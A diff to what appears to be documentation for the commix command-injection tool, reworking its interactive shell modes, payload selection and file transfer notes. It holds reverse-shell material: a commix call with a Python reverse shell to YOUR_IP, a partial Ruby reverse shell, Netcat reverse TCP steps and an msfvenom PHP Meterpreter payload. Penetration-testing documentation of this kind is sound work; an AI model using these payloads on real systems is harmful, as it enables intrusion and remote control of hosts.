@@ -53,15 +53,43 @@ Commix offers an interactive shell option for reverse TCP shells:
 python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=127.0.0.1"
 ```
 
-Once inside the commix shell:
+Once inside the commix shell, the modes follow a `use` -> `set` -> `run` flow:
 
 ```text
-commix(os_shell) > reverse_tcp
+commix(os_shell) > use reverse_tcp
 commix(reverse_tcp) > set LHOST YOUR_IP
 commix(reverse_tcp) > set LPORT 1234
-commix(reverse_tcp) > 1     # Choose Netcat reverse TCP shell
-commix(reverse_tcp_netcat) > 3  # Choose Netcat-Traditional on target host
+commix(reverse_tcp) > set payload netcat/traditional
+commix(reverse_tcp/netcat/traditional) > show options
+commix(reverse_tcp/netcat/traditional) > run
 ```
+
+The shell starts in the `os_shell` mode, where anything that is not one of its own commands is
+executed on the target host. The modes and their commands are:
+
+| Mode          | Enter with        | Commands                                                     |
+|---------------|-------------------|--------------------------------------------------------------|
+| `os_shell`    | `use os_shell`    | `<command>`, `download`, `upload`, `?`, `back`, `quit`        |
+| `reverse_tcp` | `use reverse_tcp` | `set payload`, `set`, `show options`, `run`, `?`, `back`      |
+| `bind_tcp`    | `use bind_tcp`    | `set payload`, `set`, `show options`, `run`, `?`, `back`      |
+
+> [!NOTE]
+> - Modes are selected with `use <mode>`; a bare mode name is not a command.
+> - Files are transferred with `download <remote> <local>` and `upload <local> <remote>`. If the local
+>   path of a `download` is a directory, the remote file name is kept. Over the time-related
+>   techniques the output is recovered character by character, so a transfer costs several requests
+>   per character and the file's original formatting is not preserved.
+> - Payloads are selected with `set payload <payload>`, e.g. `set payload netcat/traditional` or the
+>   fully qualified `set payload reverse_tcp/netcat/traditional`. `set payload` on its own lists every
+>   compatible payload, and an incomplete name lists the matching ones.
+> - `set LHOST`/`set LPORT` configure a reverse shell; `set RHOST`/`set LPORT` configure a bind shell.
+>   `set SRVPORT`/`set URIPATH` apply to the web delivery payloads, and `set HANDLER on` catches the
+>   shell locally instead of using an external listener. `show options` prints the current values.
+> - Setting an option again overwrites it, so there is no separate command to clear one.
+> - `run` generates the selected payload and sends it to the target.
+> - `back` deselects the current payload, and a second `back` leaves the mode.
+> - Type `?` in any mode for its command list, and press <kbd>Tab</kbd> to complete commands, option
+>   names and payload names.
 
 ---
 
@@ -136,7 +164,7 @@ ruby -rsocket -e 'exit if fork;c=TCPSocket.new("YOUR_IP",1234);while(cmd=c.gets)
 Example for Python reverse shell:
 
 ```bash
-python commix.py --url="http://TARGET_IP/commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_IP",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_IP",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'"
 ```
 
 ---
@@ -175,7 +203,8 @@ Web shells allow interactive command execution or file management via a web serv
 msfvenom -p php/meterpreter/reverse_tcp LHOST=YOUR_IP LPORT=4444 -e php/base64 -f raw > /root/Desktop/msfvenom.php
 ```
 
-*Note:* Add PHP tags manually to the file if not included:
+> [!NOTE]
+> Add PHP tags manually to the file if not included:
 
 ```php
 <?php
